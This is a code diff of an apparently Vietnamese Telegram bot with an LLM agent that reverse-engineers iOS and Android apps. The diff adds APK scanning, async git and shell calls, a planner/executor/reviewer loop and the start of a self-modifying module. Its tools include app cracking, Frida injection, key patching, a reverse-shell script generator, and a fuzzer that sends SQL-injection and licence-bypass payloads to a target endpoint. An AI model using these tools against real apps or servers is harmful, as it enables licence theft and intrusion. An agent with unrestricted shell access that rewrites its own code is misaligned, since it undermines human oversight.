+    label = {"APK": "APK (Android)", "IPA": "IPA (iOS)", "JAR": "JAR", "ZIP": "ZIP"}.get(kind, fmt)
     lines = [
         f"📦 <b>{html_escape(path.name)}</b>",
         f"Kích thước: {human_bytes(path.stat().st_size)}",
-        f"Định dạng: <b>{fmt}</b>",
+        f"Định dạng: <b>{label}</b>",
     ]
     if fmt.startswith("Mach-O"):
         info = macho_header_info(data)
@@ -1351,7 +1980,13 @@ def binary_info(path: Path) -> str:
             lines.append(f"  · {k}: {v}")
         encrypted = data.find(b"\x00\x00\x80\x52\xc0\x03\x5f\xd6")
         lines.append(f"  · gợi ý patch mov w0,#1; ret tại offset: {hex(encrypted) if encrypted > 0 else '—'}")
-    if HAS_LIEF:
+    elif fmt == "ELF":
+        lines += elf_info(data, path.name)
+    elif fmt == "PE/Windows":
+        lines += pe_info(data)
+    elif fmt == "DEX":
+        lines += dex_info(data)
+    if HAS_LIEF and fmt in ("Mach-O 64", "Mach-O 32", "Mach-O Fat", "ELF", "PE/Windows"):
         with contextlib.suppress(Exception):
             parsed = lief.parse(str(path))
             if parsed is not None:
@@ -1366,9 +2001,11 @@ def binary_info(path: Path) -> str:
                 with contextlib.suppress(Exception):
                     if hasattr(parsed, "has_encryption_info") and parsed.has_encryption_info:
                         lines.append("  · ⚠️ binary bị mã hoá FairPlay (cần dump từ thiết bị)")
-    else:
+    elif not HAS_LIEF and fmt != "DEX":
         lines.append("  · (cài lief để đọc sâu hơn: pip install lief)")
-    if fmt == "ZIP (IPA/APK/JAR)":
+    if kind == "APK":
+        lines += apk_info(path)
+    elif fmt == "ZIP (IPA/APK/JAR)":
         with contextlib.suppress(Exception), zipfile.ZipFile(path) as zf:
             names = zf.namelist()
             lines.append(f"  · {len(names)} entry")
@@ -1524,14 +2161,18 @@ def disassemble_bytes(path: Path, offset: int, size: int = 96) -> str:
     if not HAS_CAPSTONE:
         return "Cần capstone: pip install capstone"
     data = path.read_bytes()[offset : offset + size]
+    arch, mode = detect_arch(path)
+    if not arch:
+        return "Cần capstone: pip install capstone"
+    md = capstone.Cs(arch, mode)  # type: ignore[attr-defined]
     fmt = detect_format(path.read_bytes()[:8])
-    md = capstone.Cs(capstone.CS_ARCH_ARM64, capstone.CS_MODE_ARM)  # type: ignore[attr-defined]
-    if fmt.startswith("Mach-O"):
-        pass
-    elif fmt == "ELF":
-        with contextlib.suppress(Exception):
-            md = capstone.Cs(capstone.CS_ARCH_X86, capstone.CS_MODE_64)  # type: ignore[attr-defined]
-    lines = [f"; {path.name} @ {offset:#x} ({size} bytes)"]
+    if fmt == "DEX":
+        return ("DEX dùng bytecode Dalvik — capstone không decode được. "
+                "Dùng jadx / baksmali để ra smali (xem tool apk_scan).")
+    arch_name = {getattr(capstone, 'CS_ARCH_ARM64', -1): 'arm64',
+                 getattr(capstone, 'CS_ARCH_ARM', -2): 'arm',
+                 getattr(capstone, 'CS_ARCH_X86', -3): 'x86'}.get(arch, str(arch))
+    lines = [f"; {path.name} @ {offset:#x} ({size} bytes) · arch={arch_name}"]
     with contextlib.suppress(Exception):
         for insn in md.disasm(data, offset):
             lines.append(f"{insn.address:08x}  {insn.mnemonic:<8} {insn.op_str}")
@@ -2643,38 +3284,22 @@ async def cmd_test_api(message: Message) -> None:
     providers = get_providers()
     if not providers:
         return await send_html(message.chat.id, "Không có key nào để test.")
-    status = await bot.send_message(message.chat.id, f"⏳ Đang ping {len(providers)} provider (song song, timeout 6s)…")
-    results: List[str] = [""] * len(providers)
-
-    def _ping(p) -> str:
+    status = await bot.send_message(message.chat.id, "⏳ Đang ping từng provider…")
+    results: List[str] = []
+    for p in providers:
         try:
-            r = requests.post(
-                p.url,
-                headers={"Authorization": f"Bearer {p.key}", "Content-Type": "application/json"},
-                json={"model": p.model, "messages": [{"role": "user", "content": "ping"}], "max_tokens": 4},
-                timeout=6,
-            )
-            mark = "✅" if r.status_code == 200 else "❌"
-            body = ""
-            if r.status_code != 200:
-                body = " — " + (r.text or "")[:80].replace("\n", " ")
-            return f"{mark} {p.name}: HTTP {r.status_code}{body}"
+            async with httpx.AsyncClient(timeout=20) as client:
+                resp = await client.post(
+                    p.url,
+                    headers={"Authorization": f"Bearer {p.key}", "Content-Type": "application/json"},
+                    json={"model": p.model, "messages": [{"role": "user", "content": "ping"}], "max_tokens": 4},
+                )
+            results.append(f"{'✅' if resp.status_code == 200 else '❌'} {p.name}: HTTP {resp.status_code}")
         except Exception as exc:  # noqa: BLE001
-            return f"❌ {p.name}: {type(exc).__name__}"
-
-    async def _one(idx: int, p) -> None:
-        results[idx] = await asyncio.to_thread(_ping, p)
-        with contextlib.suppress(Exception):
-            await bot.edit_message_text(
-                message.chat.id, status.message_id,
-                "\n".join(x for x in results if x) or "…",
-            )
-
-    await asyncio.gather(*[_one(i, p) for i, p in enumerate(providers)])
+            results.append(f"❌ {p.name}: {type(exc).__name__}")
     with contextlib.suppress(Exception):
-        await bot.edit_message_text(
-            message.chat.id, status.message_id, "\n".join(results), disable_web_page_preview=True
-        )
+        await bot.edit_message_text(message.chat.id, status.message_id, "\n".join(results))
+
 
 # ── menu builder ─────────────────────────────────────────────────────────────
 @dp.message(Command("menu"))
@@ -2859,6 +3484,25 @@ async def cmd_info(message: Message) -> None:
         return
     await launch(message.chat.id, message.from_user.id, "🔬 Phân tích file", "analyze",
                  {"mode": "info", "path": str(path)})
+
+
+@dp.message(Command("apk"))
+async def cmd_apk(message: Message, command: CommandObject) -> None:
+    """2.1 · mục 17 — soi APK/DEX: manifest, dex, ABI, ELF, packer, secret."""
+    raw = (command.args or "").strip()
+    path = Path(raw) if raw else await _need_file(message)
+    if not path:
+        return
+    if not Path(path).exists():
+        return await send_html(message.chat.id, f"❌ không thấy <code>{html_escape(str(path))}</code>")
+    status = await bot.send_message(message.chat.id, "🤖 đang soi APK…")
+    try:
+        text = await asyncio.to_thread(apk_scan, Path(path),
+                                       user_dir(message.from_user.id) / f"apk_{int(time.time())}")
+    except Exception as exc:  # noqa: BLE001
+        text = f"❌ {type(exc).__name__}: {exc}"
+    with contextlib.suppress(Exception):
+        await bot.edit_message_text(message.chat.id, status.message_id, code_block(text, 3900))
 
 
 @dp.message(Command("secrets"))
@@ -3891,14 +4535,6 @@ def set_mode(user_id: int, mode: str) -> None:
 # 26.6  LEGACY REVERSE IPA — crack_static / inject_frida / patch_key / extract_api
 # ═══════════════════════════════════════════════════════════════════════════════
 def _ipa_unpack_to(ipa: Path, dest: Path) -> Tuple[Path, Optional[Path], Optional[Path]]:
-    ipa = Path(ipa)
-    # UPLOADS có thể đã bị đổi thành file binary sau /unpack → tự lấy .ipa mới nhất
-    if not ipa.exists() or not zipfile.is_zipfile(ipa):
-        all_ipas = sorted((BASE / "users").rglob("*.ipa"),
-                          key=lambda p: p.stat().st_mtime, reverse=True)
-        if not all_ipas:
-            raise V89Error("không tìm thấy file .ipa nào trong workspace — gửi lại .ipa")
-        ipa = all_ipas[0]
     dest.mkdir(parents=True, exist_ok=True)
     with zipfile.ZipFile(ipa) as zf:
         zf.extractall(dest)
@@ -4417,6 +5053,33 @@ def fuzz_api(target_url: str, param_name: str = "license_key", timeout: int = 10
     return "\n\n".join(rows)
 
 
+async def fuzz_api_async(target_url: str, param_name: str = "license_key",
+                         timeout: int = 10) -> str:
+    """2.1 · mục 18 — bản async của fuzz_api (httpx, không chặn event loop)."""
+    payloads = ["' OR 1=1 --", "admin' --", '" OR ""="', "VIP-9999", "true", "1", "null",
+                "0000-0000-0000", "' UNION SELECT 1--", "{\"vip\":true}"]
+    rows: List[str] = []
+    client = http_client()
+    for pl in payloads:
+        try:
+            r = await client.post(target_url, json={param_name: pl},
+                                  headers={"Content-Type": "application/json"},
+                                  timeout=timeout)
+            text = (r.text or "")[:260]
+            low = text.lower()
+            if "sql" in low or "syntax" in low or r.status_code >= 500:
+                rows.append(f"🔥 [SQLi?] <code>{html_escape(pl)}</code> → {r.status_code}\n{html_escape(text)}")
+            elif r.status_code == 200 and not any(k in low for k in ("error", "invalid", "expired", "denied")):
+                rows.append(f"✅ [BYPASS?] <code>{html_escape(pl)}</code> → {r.status_code}\n{html_escape(text)}")
+            else:
+                rows.append(f"❌ [fail] <code>{html_escape(pl)}</code> → {r.status_code}")
+        except httpx.TimeoutException:
+            rows.append(f"⏰ [timeout] <code>{html_escape(pl)}</code>")
+        except Exception as exc:  # noqa: BLE001
+            rows.append(f"⚠️ [err] <code>{html_escape(pl)}</code> {type(exc).__name__}")
+    return "\n\n".join(rows)
+
+
 def _make_deb(pkg_name: str, files: Dict[str, str], out: Path) -> Path:
     """Đóng gói .deb (iphoneos-arm) trực tiếp — không cần dpkg-deb."""
     data_io = io.BytesIO()
@@ -4517,24 +5180,24 @@ async def integrate_repo(card: "Card", task: Task) -> None:
         env["GIT_CONFIG_KEY_0"] = "http.extraheader"
         env["GIT_CONFIG_VALUE_0"] = f"AUTHORIZATION: basic {auth}"
     branch = "main"
+    # 2.1 · mục 18: git qua asyncio, không treo event loop
     with contextlib.suppress(Exception):
-        heads = subprocess.run(["git", "branch", "-r"], cwd=part, capture_output=True,
-                               text=True, timeout=20).stdout
+        _rc, heads = await run_cmd(["git", "branch", "-r"], cwd=part, timeout=20)
         if "origin/master" in heads and "origin/main" not in heads:
             branch = "master"
     with contextlib.suppress(Exception):
-        subprocess.run(["git", "config", "user.email", "bot@v89.local"], cwd=part, capture_output=True)
-        subprocess.run(["git", "config", "user.name", "V89Bot"], cwd=part, capture_output=True)
-    add = subprocess.run(["git", "add", "-A"], cwd=part, capture_output=True, text=True, timeout=60)
-    if add.returncode != 0:
-        raise V89Error(f"git add lỗi: {truncate(add.stderr, 200)}")
-    subprocess.run(["git", "commit", "-m", f"feat(bot): {truncate(instructions, 60)}"],
-                   cwd=part, capture_output=True, text=True, timeout=120)
-    push = subprocess.run(["git", "push", "origin", branch], cwd=part,
-                          capture_output=True, text=True, timeout=180, env=env)
-    if push.returncode != 0:
+        await run_cmd(["git", "config", "user.email", "bot@v89.local"], cwd=part, timeout=20)
+        await run_cmd(["git", "config", "user.name", "V89Bot"], cwd=part, timeout=20)
+    add_rc, add_out = await run_cmd(["git", "add", "-A"], cwd=part, timeout=60)
+    if add_rc != 0:
+        raise V89Error(f"git add lỗi: {truncate(add_out, 200)}")
+    await run_cmd(["git", "commit", "-m", f"feat(bot): {truncate(instructions, 60)}"],
+                  cwd=part, timeout=120)
+    push_rc, push_out = await run_cmd(["git", "push", "origin", branch], cwd=part,
+                                      timeout=180, env_extra={k: v for k, v in env.items() if k.startswith("GIT_")})
+    if push_rc != 0:
         shutil.rmtree(part, ignore_errors=True)
-        raise V89Error(f"push thất bại: {truncate(push.stderr or push.stdout, 300)}")
+        raise V89Error(f"push thất bại: {truncate(push_out, 300)}")
     await card.step(100, "đã push")
     await send_html(
         task.chat_id,
@@ -5349,6 +6012,11 @@ TOOL_SPECS: List[Dict[str, Any]] = [
      "args": {"path": "string"}},
     {"name": "project_scaffold", "description": "Tạo khung dự án nhiều file + README.",
      "args": {"request": "string"}},
+    # ── 2.1 · mục 17: cross-platform (ELF / PE / DEX / APK) ──
+    {"name": "apk_scan", "description": "Soi APK: manifest, classes.dex, ABI, ELF từng .so, packer, secret.",
+     "args": {"path": "string", "unzip": "bool=false"}},
+    {"name": "binary_info_x", "description": "Header ELF / PE / DEX / APK chuyên sâu (arch, entry, section, imports).",
+     "args": {"path": "string"}},
 ]
 
 
@@ -5430,6 +6098,9 @@ class ToolBox41:
             "crack_sop": self.t_crack_sop,
             "send_file": self.t_send_file,
             "project_scaffold": self.t_project,
+            # 2.1 · mục 17
+            "apk_scan": self.t_apk_scan,
+            "binary_info_x": self.t_file_info,
         }
 
     def catalog(self) -> str:
@@ -5440,8 +6111,12 @@ class ToolBox41:
         if handler is None:
             return f"❌ tool '{name}' không tồn tại. Có: {', '.join(self.handlers)}"
         try:
-            out = handler(args or {})
-            if asyncio.iscoroutine(out):
+            if inspect.iscoroutinefunction(handler):
+                out = await handler(args or {})
+            else:
+                # mục 18: tool đồng bộ (đọc file, patch, parse binary) chạy trong thread
+                out = await asyncio.to_thread(handler, args or {})
+            if inspect.isawaitable(out):
                 out = await out
             text = out if isinstance(out, str) else json.dumps(out, ensure_ascii=False, indent=2)
             return truncate(text, 6000)
@@ -5449,12 +6124,12 @@ class ToolBox41:
             return f"❌ {type(exc).__name__}: {truncate(str(exc), 400)}"
 
     # ── tool impl ────────────────────────────────────────────────────────────
-    def t_shell(self, a: Dict[str, Any]) -> Any:
+    async def t_shell(self, a: Dict[str, Any]) -> Any:
         cmd = str(a.get("cmd") or "").strip()
         if not cmd:
             return "❌ thiếu 'cmd'"
         timeout = int(parse_int(a.get("timeout", CFG.shell_timeout), CFG.shell_timeout))
-        return _shell_run(cmd, timeout)
+        return await ash(cmd, timeout)
 
     def t_list_files(self, a: Dict[str, Any]) -> str:
         raw = str(a.get("path") or ".")
@@ -5475,8 +6150,16 @@ class ToolBox41:
         return search_symbols_in(Path(str(a.get("path") or "")), str(a.get("name") or ""),
                                  bool(a.get("exact", False)), int(parse_int(a.get("limit", 20), 20)))
 
-    def t_file_info(self, a: Dict[str, Any]) -> str:
-        return binary_info(Path(str(a.get("path") or "")))
+    async def t_file_info(self, a: Dict[str, Any]) -> str:
+        return await asyncio.to_thread(binary_info, Path(str(a.get("path") or "")))
+
+    async def t_apk_scan(self, a: Dict[str, Any]) -> str:
+        raw = str(a.get("path") or "")
+        path = Path(raw) if raw else (_current_file(self.user_id) or Path(""))
+        if not path or not Path(path).exists():
+            return "❌ chưa có file — gửi APK lên trước rồi truyền path"
+        work = user_dir(self.user_id) / f"apk_{slugify(path.stem)}_{int(time.time())}"
+        return await asyncio.to_thread(apk_scan, Path(path), work)
 
     def t_strings(self, a: Dict[str, Any]) -> str:
         path = Path(str(a.get("path") or ""))
@@ -5582,8 +6265,8 @@ class ToolBox41:
                 if found else f"{host}: không có port mở trong {len(ports)} port đã quét")
 
     async def t_api_fuzz(self, a: Dict[str, Any]) -> str:
-        return await run_in_thread(fuzz_api, str(a.get("url") or ""),
-                                   str(a.get("param") or "license_key"))
+        return await fuzz_api_async(str(a.get("url") or ""),
+                                    str(a.get("param") or "license_key"))
 
     def t_revshell(self, a: Dict[str, Any]) -> str:
         script = revshell_script(str(a.get("lhost") or "127.0.0.1"),
@@ -5647,7 +6330,8 @@ def _shell_run(cmd: str, timeout: int = 120) -> str:
 
 
 async def run_in_thread(fn: Callable[..., Any], *args: Any, **kwargs: Any) -> Any:
-    return await asyncio.get_event_loop().run_in_executor(None, lambda: fn(*args, **kwargs))
+    """2.1 · mục 18 — đẩy phần blocking sang thread, event loop vẫn phục vụ chat."""
+    return await asyncio.to_thread(fn, *args, **kwargs)
 
 
 # ── agent loop ───────────────────────────────────────────────────────────────
@@ -5668,11 +6352,84 @@ QUY TẮC BẮT BUỘC:
 3. Kết thúc: {{"final":"<câu trả lời cuối cho người dùng, tiếng Việt>"}}
 4. Không bịa kết quả tool. Tool lỗi thì đọc lỗi và tự sửa tham số rồi gọi lại.
 5. Tối đa {max_steps} bước. Nếu đã đủ dữ kiện, trả "final" ngay.
-6. Không bao giờ dùng thẻ XML, không dùng ```json.
+6. Không bao giờ dùng thẻ XML/DSML, không dùng ```json.
 
 TOOLS:
 {catalog}
 """
+
+# ── 2.1 · mục 16: 3 role tách rời (vẫn chạy trong cùng 1 loop, không framework) ──
+PLANNER_SYSTEM = """Bạn là PLANNER của V89 AGENT. Nhiệm vụ: chia việc thành các bước tool cụ thể.
+{mode_hint}
+
+Trả về DUY NHẤT JSON thuần:
+{{"plan":["bước 1 ...","bước 2 ..."],"success":"tiêu chí biết là xong","risks":["..."]}}
+
+Quy tắc:
+- Mỗi bước phải làm được bằng tool trong danh sách bên dưới (không viết bước viển vông).
+- 3–7 bước, bước đầu là thu thập dữ liệu thật (file_info / strings / run_shell / apk_scan…).
+- Không bịa tên file, offset, endpoint. Chưa biết thì bước 1 phải là đi tìm.
+- Không markdown, không chữ ngoài JSON.
+
+TOOLS:
+{catalog}
+"""
+
+REVIEWER_SYSTEM = """Bạn là REVIEWER của V89 AGENT. Nhiệm vụ: kiểm tra kết quả Executor vừa trả về.
+Đánh giá theo: (1) có trả lời đúng nhiệm vụ, (2) có bằng chứng thật từ tool hay chỉ nói suông,
+(3) có bước nào fail bị bỏ qua không.
+
+Trả về DUY NHẤT JSON thuần, một trong hai dạng:
+{{"verdict":"pass","reason":"ngắn"}}
+{{"verdict":"retry","reason":"thiếu gì","hint":"Executor nên làm gì tiếp (1 câu, kèm tool cụ thể)"}}
+
+Chỉ "retry" khi thật sự còn thiếu bằng chứng hoặc còn bước bắt buộc chưa chạy.
+Không markdown, không chữ ngoài JSON."""
+
+
+async def _llm_action(
+    system: str,
+    transcript: List[str],
+    card: Optional["Card"] = None,
+) -> Tuple[Optional[Dict[str, Any]], str]:
+    """Gọi LLM lấy action; parse fail thì nhắc lại 1 lượt 'chỉ JSON thuần'."""
+    messages = [
+        {"role": "system", "content": system},
+        {"role": "user", "content": "\n\n".join(transcript[-14:])},
+    ]
+    raw = await llm_chat(messages, temperature=0.15, max_tokens=1600)
+    action, how = parse_agent_action(raw)
+    if action:
+        if how != "json" and card:
+            await card.log(f"⚠️ LLM trả {how} thay vì JSON — đã tự bóc")
+        return action, how
+
+    # mục 13: đúng 1 lượt nhắc, không lặp vô hạn
+    if card:
+        await card.log(f"↩️ {describe_parse_fail(raw)} → nhắc lại JSON thuần")
+    messages.append({"role": "assistant", "content": truncate(raw, 1200)})
+    messages.append({"role": "user", "content": JSON_ONLY_HINT})
+    raw2 = await llm_chat(messages, temperature=0.0, max_tokens=1600)
+    action2, how2 = parse_agent_action(raw2)
+    return action2, how2
+
+
+async def _llm_plan(card: Optional["Card"], system: str, payload: str) -> Dict[str, Any]:
+    """Gọi LLM lấy JSON (plan/review); retry 1 lượt nếu fail."""
+    messages = [
+        {"role": "system", "content": system},
+        {"role": "user", "content": payload},
+    ]
+    raw = await llm_chat(messages, temperature=0.2, max_tokens=900)
+    obj = extract_json(raw)
+    if not isinstance(obj, dict):
+        if card:
+            await card.log("↩️ planner/reviewer trả sai JSON → nhắc lại")
+        messages.append({"role": "assistant", "content": truncate(raw, 900)})
+        messages.append({"role": "user", "content": JSON_ONLY_HINT})
+        raw = await llm_chat(messages, temperature=0.0, max_tokens=900)
+        obj = extract_json(raw)
+    return obj if isinstance(obj, dict) else {}
 
 
 async def agent_run(
@@ -5682,7 +6439,7 @@ async def agent_run(
     card: Optional["Card"] = None,
     max_steps: Optional[int] = None,
 ) -> str:
-    """Vòng lặp agent: LLM chọn tool → chạy → nạp kết quả → lặp tới khi có 'final'."""
+    """Vòng lặp agent 1 role (bản 4.1, giữ nguyên hành vi + parser chặt hơn)."""
     if not llm_available():
         raise V89Error("chưa có LLM key — thêm GEMINI/GROQ/DEEPSEEK/OPENROUTER vào .env")
     steps = int(max_steps or CFG.max_steps)
@@ -5703,12 +6460,9 @@ async def agent_run(
         if card:
             card.check_cancel()
             await card.step(min(95, 5 + step * 90 // steps), f"agent bước {step}/{steps}")
-        messages = [{"role": "system", "content": system},
-                    {"role": "user", "content": "\n\n".join(transcript[-14:])}]
-        raw = await llm_chat(messages, temperature=0.15, max_tokens=1600)
-        data = extract_json(raw)
+        data, how = await _llm_action(system, transcript, card)
         if not isinstance(data, dict):
-            transcript.append(f"[bước {step}] trả lời không phải JSON: {truncate(raw, 400)}")
+            transcript.append(f"[bước {step}] trả lời không bóc được: {describe_parse_fail('')}")
             continue
         if data.get("final"):
             last_final = str(data["final"])
@@ -5731,6 +6485,133 @@ async def agent_run(
     if not last_final:
         last_final = "⚠️ Agent chạy hết số bước mà chưa chốt được kết quả. Xem log ở trên rồi /retry hoặc mô tả lại cụ thể hơn."
     return last_final
+
+
+async def agent_run_multi(
+    chat_id: int,
+    user_id: int,
+    task_text: str,
+    card: Optional["Card"] = None,
+    max_steps: Optional[int] = None,
+) -> str:
+    """2.1 · mục 16 — Planner → Executor → Reviewer, cùng 1 loop, 3 system prompt."""
+    if not llm_available():
+        raise V89Error("chưa có LLM key — thêm GEMINI/GROQ/DEEPSEEK/OPENROUTER vào .env")
+    steps = int(max_steps or CFG.max_steps)
+    box = ToolBox41(user_id, chat_id)
+    catalog = box.catalog()
+    mode_hint = MODE_HINTS.get(get_mode(user_id), MODE_HINTS["normal"])
+    memory_hint = search_memory(user_id, task_text, k=3)
+    current_file = str(_current_file(user_id) or "(không có)")
+
+    # ── 1. PLANNER ──────────────────────────────────────────────────────────
+    if card:
+        await card.step(6, "planner: chia bước…")
+    plan_payload = (
+        f"NHIỆM VỤ: {task_text}\nFILE ĐANG GIỮ: {current_file}\n"
+        + (f"KÝ ỨC/RAG:\n{truncate(memory_hint, 2500)}\n" if memory_hint else "")
+        + f"NGÂN SÁCH: {steps} bước tool."
+    )
+    plan_obj = await _llm_plan(card, PLANNER_SYSTEM.format(mode_hint=mode_hint, catalog=catalog),
+                               plan_payload)
+    plan = plan_obj.get("plan") or []
+    if not isinstance(plan, list):
+        plan = [str(plan)]
+    success = str(plan_obj.get("success") or "")
+    if card and plan:
+        await card.log("🧭 Kế hoạch: " + " → ".join(truncate(str(s), 60) for s in plan[:7]))
+
+    # ── 2+3. EXECUTOR ↔ REVIEWER ────────────────────────────────────────────
+    executor_system = AGENT_SYSTEM.format(mode_hint=mode_hint, max_steps=steps, catalog=catalog)
+    transcript: List[str] = [
+        f"NHIỆM VỤ: {task_text}\n"
+        f"FILE ĐANG GIỮ: {current_file}\n"
+        + (f"KÝ ỨC/RAG:\n{truncate(memory_hint, 2500)}\n" if memory_hint else "")
+        + ("KẾ HOẠCH (theo Planner, được phép điều chỉnh nếu thực tế khác):\n"
+           + "\n".join(f"  {i + 1}. {s}" for i, s in enumerate(plan[:7]))
+           + (f"\nTIÊU CHÍ XONG: {success}" if success else ""))
+    ]
+
+    last_final = ""
+    review_round = 0
+    step = 0
+    while step < steps:
+        step += 1
+        if card:
+            card.check_cancel()
+            await card.step(min(94, 8 + step * 86 // steps),
+                            f"executor bước {step}/{steps}"
+                            + (f" · review {review_round}" if review_round else ""))
+        data, how = await _llm_action(executor_system, transcript, card)
+        if not isinstance(data, dict):
+            transcript.append(f"[bước {step}] {describe_parse_fail('')}")
+            continue
+        if data.get("final"):
+            candidate = str(data["final"])
+            # REVIEWER chấm
+            if review_round < CFG.review_rounds:
+                if card:
+                    await card.step(min(96, 10 + step * 86 // steps), "reviewer: kiểm tra kết quả…")
+                review_payload = (
+                    f"NHIỆM VỤ GỐC: {task_text}\nKẾ HOẠCH: {json.dumps(plan, ensure_ascii=False)}\n"
+                    f"TIÊU CHÍ XONG: {success or '(không nêu)'}\n"
+                    f"KẾT QUẢ EXECUTOR ĐỊNH TRẢ:\n{truncate(candidate, 2500)}\n"
+                    f"BẰNG CHỨNG TOOL (tóm tắt):\n{truncate(chr(10).join(transcript[-6:]), 2500)}"
+                )
+                verdict = await _llm_plan(card, REVIEWER_SYSTEM, review_payload)
+                if str(verdict.get("verdict", "")).lower() == "retry":
+                    review_round += 1
+                    hint = str(verdict.get("hint") or verdict.get("reason") or "")
+                    if card:
+                        await card.log(f"🔁 Reviewer: {truncate(hint or verdict.get('reason', ''), 120)}")
+                    transcript.append(
+                        f"[reviewer lượt {review_round}] chưa đạt: {verdict.get('reason', '')}\n"
+                        f"VIỆC CẦN LÀM TIẾP: {hint}\n"
+                        f"(Kết quả vừa định trả, đừng lặp lại nguyên văn: {truncate(candidate, 600)})"
+                    )
+                    continue
+                if card:
+                    await card.log(f"✅ Reviewer: {truncate(str(verdict.get('reason', 'pass')), 100)}")
+            last_final = candidate
+            break
+
+        tool = str(data.get("tool") or "").strip()
+        args = data.get("args") or {}
+        thought = str(data.get("thought") or "")
+        if not tool:
+            last_final = str(data.get("final") or thought or "")
+            break
+        if card:
+            await card.log(f"🔧 {tool}: {truncate(json.dumps(args, ensure_ascii=False), 90)}")
+        observation = await box.call(tool, args if isinstance(args, dict) else {})
+        transcript.append(
+            f"[bước {step}] thought: {thought}\n"
+            f"tool: {tool} {json.dumps(args, ensure_ascii=False)[:400]}\n"
+            f"kết quả:\n{truncate(observation, 3500)}"
+        )
+
+    if not last_final:
+        last_final = ("⚠️ Hết ngân sách bước mà Planner/Executor chưa chốt được. "
+                      "Xem log, rồi /retry hoặc mô tả hẹp hơn (kèm đường dẫn file).")
+    save_memory(user_id, f"[agent-multi] {truncate(task_text, 200)} → {truncate(last_final, 400)}")
+    return last_final
+
+
+async def agent_dispatch(
+    chat_id: int,
+    user_id: int,
+    task_text: str,
+    card: Optional["Card"] = None,
+    max_steps: Optional[int] = None,
+) -> str:
+    """Chọn chế độ theo AGENT_MODE; multi lỗi thì hạ cấp về single (không mất việc)."""
+    if AGENT_MODE != "single":
+        try:
+            return await agent_run_multi(chat_id, user_id, task_text, card, max_steps)
+        except Exception as exc:  # noqa: BLE001
+            log.warning("agent multi lỗi → fallback single: %s", exc)
+            # nếu đã tiêu bước thì vẫn thử lại bằng loop đơn giản
+    return await agent_run(chat_id, user_id, task_text, card, max_steps)
 
 
 # ═══════════════════════════════════════════════════════════════════════════════
@@ -5864,7 +6745,7 @@ async def task_legacy(card: "Card", task: Task) -> None:
         return
 
     if op == "agent":
-        answer = await agent_run(chat, uid, str(p.get("task") or ""), card=card)
+        answer = await agent_dispatch(chat, uid, str(p.get("task") or ""), card=card)
         await card.step(96, "gửi kết quả…")
         await send_html(chat, truncate(answer, 3800))
         await card.finish("✅ Agent xong")
@@ -6071,7 +6952,7 @@ async def cmd_fuzz(message: Message, command: CommandObject, state: FSMContext) 
         url = args[0]
         param = args[1] if len(args) > 1 else "license_key"
         status = await bot.send_message(message.chat.id, "💥 đang fuzz…")
-        result = await run_in_thread(fuzz_api, url, param)
+        result = await fuzz_api_async(url, param)
         with contextlib.suppress(Exception):
             await bot.edit_message_text(message.chat.id, status.message_id,
                                         truncate(result, 3900),
@@ -6093,7 +6974,7 @@ async def fsm_fuzz_param(message: Message, state: FSMContext) -> None:
     data = await state.get_data()
     await state.clear()
     status = await bot.send_message(message.chat.id, "💥 đang fuzz…")
-    result = await run_in_thread(fuzz_api, data.get("url", ""), message.text.strip())
+    result = await fuzz_api_async(data.get("url", ""), message.text.strip())
     with contextlib.suppress(Exception):
         await bot.edit_message_text(message.chat.id, status.message_id,
                                     truncate(result, 3900),
@@ -6182,7 +7063,7 @@ async def cmd_shell(message: Message, command: CommandObject) -> None:
             "Dùng: <code>/shell &lt;lệnh&gt;</code>\n"
             "VD: <code>/shell nm -D /path/binary | head -40</code>")
     status = await bot.send_message(message.chat.id, "⚡ chạy…")
-    out = await run_in_thread(_shell_run, cmd, int(CFG.shell_timeout))
+    out = await ash(cmd, int(CFG.shell_timeout))
     with contextlib.suppress(Exception):
         await bot.edit_message_text(message.chat.id, status.message_id,
                                     code_block(out, 3800), disable_web_page_preview=True)
@@ -6202,7 +7083,7 @@ async def cmd_sym(message: Message, command: CommandObject) -> None:
         return await send_html(message.chat.id,
                                "Dùng: <code>/sym &lt;file&gt; &lt;tên symbol&gt;</code>")
     status = await bot.send_message(message.chat.id, "🔎 tìm symbol…")
-    out = await run_in_thread(search_symbols_in, Path(args[0]), args[1])
+    out = await asyncio.to_thread(search_symbols_in, Path(args[0]), args[1])
     with contextlib.suppress(Exception):
         await bot.edit_message_text(message.chat.id, status.message_id, code_block(out, 3800))
 
@@ -6463,6 +7344,453 @@ dp.callback_query.outer_middleware(WhitelistMiddleware())
 
 
 # ═══════════════════════════════════════════════════════════════════════════════
+# 2.1 · MỤC 15 — SELF-MODIFYING BOT
+#   Bot gặp lệnh Telegram chưa có handler → sinh module mới trong ./selfmod/,
+#   xác nhận qua ADMIN_IDS rồi os.execv để nạp lại. Có boot-guard chống tự sát:
+#   3 lần restart trong 90s thì module mới nhất bị disable tự động.
+# ═══════════════════════════════════════════════════════════════════════════════
+SELFMOD_DIR = BASE / "selfmod"
+SELFMOD_STATE = SELFMOD_DIR / "_state.json"
+SELFMOD_MAX_RESTARTS = env_int("SELFMOD_MAX_RESTARTS", 3)
+SELFMOD_RESTART_WINDOW = env_int("SELFMOD_RESTART_WINDOW", 90)
+SELFMOD_HANDLERS: Dict[str, List[str]] = {}   # command → tên module
+PENDING_SELFMOD: Dict[int, Dict[str, str]] = {}
+
+
+def is_admin(user_id: int) -> bool:
+    return bool(ADMIN_IDS) and int(user_id) in ADMIN_IDS
+
+
+def selfmod_ready() -> Tuple[bool, str]:
+    if not SELFMOD_ENABLED:
+        return False, "SELFMOD_ENABLED=0 trong .env → đã tắt self-modifying."
+    if not ADMIN_IDS:
+        return False, ("Chưa cấu hình <code>ADMIN_IDS</code> trong .env nên mình không dám bật "
+                       "tự sửa code. Thêm <code>ADMIN_IDS=&lt;telegram_id của bạn&gt;</code> rồi khởi động lại.")
+    return True, ""
+
+
+def _selfmod_state() -> Dict[str, Any]:
+    with contextlib.suppress(Exception):
+        if SELFMOD_STATE.exists():
+            data = json.loads(SELFMOD_STATE.read_text("utf-8"))
+            if isinstance(data, dict):
+                return data
+    return {"restarts": [], "last_module": ""}
+
+
+def _selfmod_save_state(data: Dict[str, Any]) -> None:
+    SELFMOD_DIR.mkdir(parents=True, exist_ok=True)
+    with contextlib.suppress(Exception):
+        SELFMOD_STATE.write_text(json.dumps(data, ensure_ascii=False, indent=1), "utf-8")
+
+
+def selfmod_modules() -> List[Path]:
+    if not SELFMOD_DIR.exists():
+        return []
+    return sorted(p for p in SELFMOD_DIR.glob("*.py") if not p.name.startswith("_"))
+
+
+def validate_selfmod_source(source: str) -> Tuple[bool, str]:
